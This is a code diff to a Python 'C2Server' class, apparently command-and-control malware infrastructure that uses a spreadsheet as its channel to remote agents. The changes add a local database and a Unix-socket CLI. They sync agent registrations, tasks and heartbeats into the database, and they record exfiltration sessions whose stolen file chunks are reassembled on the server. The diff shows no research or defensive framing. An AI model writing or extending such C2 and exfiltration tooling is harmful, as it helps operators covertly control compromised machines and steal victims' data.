@@ -45,6 +45,16 @@ class C2Server:
         self.running = False
         self.registration_monitor_enabled = True  # Enable automatic agent provisioning
 
+        # Initialize database for state caching
+        from server.database import C2Database
+        self.db = C2Database()
+        print("[+] Local database initialized")
+
+        # Initialize CLI server (Unix socket)
+        from server.cli_server import CLIServer
+        self.cli_server = CLIServer(self.db, self.master_manager)
+        print("[+] CLI server initialized")
+
     def _ensure_master_sheet(self):
         """Ensure master sheet exists, create if needed"""
         global MASTER_SHEET_ID
@@ -170,15 +180,21 @@ class C2Server:
         print("[*] Registration monitor stopped")
 
     def discover_agents(self):
-        """Poll master sheet for registered agents"""
+        """Poll master sheet for registered agents and sync to database"""
         try:
             agents = self.master_manager.get_all_agents()
+
+            # Increment API call counter
+            self.db.increment_api_call()
 
             for agent_record in agents:
                 agent_id = agent_record.get('Agent_ID')
 
                 if not agent_id:
                     continue
+
+                # Sync agent to database
+                self.db.upsert_agent(agent_record)
 
                 # Check if this is a new agent
                 if agent_id not in self.active_agents:
@@ -211,26 +227,56 @@ class C2Server:
             print(f"[!] Error discovering agents: {e}")
 
     def monitor_agent(self, agent_id: str):
-        """Monitor a specific agent for new data"""
+        """Monitor a specific agent for new data and sync to database"""
         session = self.active_agents.get(agent_id)
         if not session:
             return
 
         try:
+            # Get tasks and sync to database
+            tasks = session.get_all_tasks()
+            self.db.increment_api_call()  # Count API call
+
+            for task in tasks:
+                task['agent_id'] = agent_id  # Add agent_id for database
+                self.db.upsert_task(task)
+
+            # Get heartbeats and update agent status
+            heartbeats = session.get_heartbeats(1)
+            if heartbeats:
+                latest_hb = heartbeats[-1]
+                self.db.update_agent_heartbeat(
+                    agent_id,
+                    float(latest_hb.get('CPU_Percent', 0.0)),
+                    float(latest_hb.get('Memory_Percent', 0.0)),
+                    bool(latest_hb.get('Network_Active', True))
+                )
+
             # Get exfiltration data
             exfil_data = session.get_exfil_data()
+            self.db.increment_api_call()  # Count API call
 
             if exfil_data:
                 # Group by session
                 grouped = self.file_reconstructor.group_by_session(exfil_data)
 
                 for session_id, chunks in grouped.items():
+                    # Analyze session
+                    analysis = self.file_reconstructor.analyze_session(session_id, chunks)
+
+                    # Sync exfil session to database
+                    self.db.update_exfil_session(
+                        session_id,
+                        agent_id,
+                        analysis['data_type'],
+                        analysis['chunks_received'],
+                        analysis['total_chunks'],
+                        analysis['complete']
+                    )
+
                     # Check if we've already processed this session
                     if session_id in session.exfil_sessions:
                         continue
-
-                    # Analyze session
-                    analysis = self.file_reconstructor.analyze_session(session_id, chunks)
 
                     if analysis['complete']:
                         print(f"\n[+] Complete session detected: {session_id}")
@@ -313,6 +359,9 @@ class C2Server:
         print("\n[*] Starting background services...\n")
 
         self.running = True
+
+        # Start CLI server
+        self.cli_server.start()
 
         # Start registration monitor in background thread
         import threading
